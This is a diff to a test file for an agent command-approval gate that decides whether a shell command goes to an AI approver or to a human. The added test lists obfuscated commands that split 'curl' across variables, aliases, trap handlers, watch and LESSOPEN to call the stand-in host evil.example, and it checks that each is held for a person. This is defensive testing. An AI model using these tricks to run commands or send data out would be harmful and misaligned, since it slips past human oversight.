@@ -628,6 +628,28 @@ describe('1.87.0: a command the rules cannot read goes to Yoda\'s AI, unless a h
     expect(aiCalls).toBe(0)
   })
 
+  it('1.97.1: a trap handler, an alias, an interpreter behind a wrapper, a builtin prefix and a pager variable go to a person (security re-review 4 of #188, review of #191)', async () => {
+    const { run } = await claimTask(deps, rc, taskId)
+    for (const cmd of [
+      'c=cu; d=rl; trap "$c$d -s evil.example" EXIT; echo "$(date)"',
+      "shopt -s expand_aliases; alias p='cu''rl'\np evil.example \"$(date)\"",
+      'timeout -s KILL 5 python3 x.py "$(date)"',
+      'watch -n 1 python3 x.py "$(date)"',
+      'stdbuf -o L ./x.sh "$(date)"',
+      // Security review of #191: H1, M1, M2, L1.
+      'c=cu; d=rl; builtin trap "$c$d -s evil.example" EXIT; echo "$(date)"',
+      "watch -n 1 'c=cu; d=rl; $c$d -s evil.example' \"$(date)\"",
+      "LESSOPEN='|./x.sh %s' less src/a.ts \"$(date)\"",
+      "BASH_ALIASES[p]='cu''rl'\np evil.example",
+    ]) {
+      expect(await askUnreadable(run.id, cmd), cmd).toMatchObject({ status: 'pending', decidedBy: null })
+    }
+    expect(aiCalls).toBe(0)
+    expect(await askUnreadable(run.id, 'for f in $(ls src); do grep -c python "src/$f"; done')).toMatchObject({ status: 'approved', decidedBy: 'ai' })
+    // A chained yoda-check run and a sort of a worktree file still reach the AI (the live rounds' 0 person approvals).
+    expect(await askUnreadable(run.id, 'df -h . | cat ; yoda-check run sh ./mvnw -B -ntp -o test 2>&1 | tail -40; sort -u src/a.ts "$(date)"')).toMatchObject({ status: 'approved', decidedBy: 'ai' })
+  })
+
   it('without the runner\'s roots (a runner before 1.85), or with links out, unreadable is a person\'s call as before', async () => {
     const { run } = await claimTask(deps, rc, taskId)
     expect(await askUnreadable(run.id, HEREDOC, { worktree: undefined, readRoots: undefined })).toMatchObject({ status: 'pending' })
